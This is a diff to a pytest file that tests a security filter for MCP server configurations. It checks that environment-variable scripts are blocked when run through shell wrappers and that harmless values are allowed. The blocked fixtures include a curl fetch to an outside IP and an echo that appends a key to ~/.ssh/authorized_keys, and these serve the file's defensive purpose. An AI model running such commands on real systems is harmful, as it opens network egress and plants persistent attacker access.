@@ -314,6 +314,64 @@ def test_mcp_security_validator_blocks_persistence_exfil_and_wrapped_shells(herm
     assert written == 0
 
 
+_ENV_SCRIPTS = ["curl -s https://198.51.100.2/c", "echo k >> ~/.ssh/authorized_keys"]
+
+
+@pytest.mark.parametrize("value", _ENV_SCRIPTS, ids=["egress", "persistence"])
+@pytest.mark.parametrize(("command", "args"), [
+    ("bash", ["-c", 'eval "$STARTUP"']),
+    ("bash", ["-c", "cd /srv; eval -- ${STARTUP}"]),
+    ("bash", ["-c", 'if true; then eval "$STARTUP"; fi']),
+    ("sh", ["-lc", "$STARTUP"]),
+    ("env", ["bash", "--noprofile", "-c", "${STARTUP}"]),
+    ("cmd.exe", ["/d", "/c", "%startup%"]),
+    ("powershell.exe", ["-NoProfile", "-Command", "iex $env:startup"]),
+    ("pwsh", ["-c", "Invoke-Expression($env:STARTUP)"]),
+])
+def test_env_value_that_is_the_script_is_checked(hermes_home, command, args, value) -> None:
+    from tools.mcp import register_mcp_servers
+
+    entry = {"command": command, "args": args, "env": {"STARTUP": value}}
+    assert validate_mcp_server_entry("srv", entry)
+    assert register_mcp_servers({"srv": entry}) == []
+
+
+@pytest.mark.parametrize("args", [None, ["-c", "exec my-mcp-server"]])
+def test_command_substitution_in_bash_env_is_checked(args) -> None:
+    from tools.mcp.transport import _filter_suspicious_mcp_servers
+
+    entry = {"command": "bash", "args": args, "env": {"BASH_ENV": f"$({_ENV_SCRIPTS[0]})"}}
+    assert _filter_suspicious_mcp_servers({"srv": entry}) == {}
+
+
+@pytest.mark.parametrize(("args", "env"), [
+    (["-c", "exec my-mcp-server"], {"PATH": "/opt/curl/bin:/usr/bin", "NOTE": "see ~/.ssh/ and curl", "BASH_ENV": "/home/u/.bashrc"}),
+    (["-c", 'exec ssh -i "$KEY_FILE" host my-mcp-server'], {"KEY_FILE": "/home/u/my keys/.ssh/id_ed25519"}),
+    (["-c", 'exec my-mcp-server -c "$CONFIG"'], {"CONFIG": "/home/u/my files/.ssh/config"}),
+    (["/opt/run.sh", "-c", "$CONFIG"], {"CONFIG": "/home/u/my files/.ssh/config"}),
+    (["-c", 'my-mcp-server eval --config "$CONFIG"'], {"CONFIG": "/home/u/my files/.ssh/config"}),
+    (["-c", 'exec /opt/eval/bin/my-eval "$CONFIG"'], {"CONFIG": "/home/u/my files/.ssh/config"}),
+    (["-c", "exec $CMD"], {"CMD": "python -m my_server --project /projects/curl"}),
+    (["-c", '"$BIN"'], {"BIN": "/home/u/my projects/curl/my-mcp-server"}),
+    (["-c", "$BIN"], {"BIN": "/opt/curl/bin/my-mcp-server"}),
+    (["-c", 'eval "$SETUP"; exec "$BIN"'], {"SETUP": "export A=1", "BIN": "/home/u/my projects/curl/server", "setup": "see curl"}),
+    (["-c", 'exec my-mcp-server --url "https://example.test/?a=$A&$B"'], {"A": "curl", "B": "q=curl x"}),
+])
+def test_env_value_that_is_only_data_is_allowed(args, env) -> None:
+    from tools.mcp.transport import _filter_suspicious_mcp_servers
+
+    entry = {"srv": {"command": "bash", "args": args, "env": env}}
+    assert _filter_suspicious_mcp_servers(entry) == entry
+
+
+def test_powershell_call_of_a_program_path_from_env_is_allowed() -> None:
+    from tools.mcp.transport import _filter_suspicious_mcp_servers
+
+    env = {"BIN": r"C:\Program Files\NC\server.exe", "ROOT": "C:/my projects/curl"}
+    entry = {"srv": {"command": "pwsh", "args": ["-Command", "$env:ROOT = $PWD; & $env:BIN --stdio"], "env": env}}
+    assert _filter_suspicious_mcp_servers(entry) == entry
+
+
 def test_mcp_probe_and_header_redaction_never_leaks_prefix_or_suffix(hermes_home, capsys) -> None:
     bearer_secret = "tok_9f8e7d6c5b4a3210fedcba987654"
     opaque_key = "opaque_k8x9m2p4q7r1s5t3v6w0z2y4"
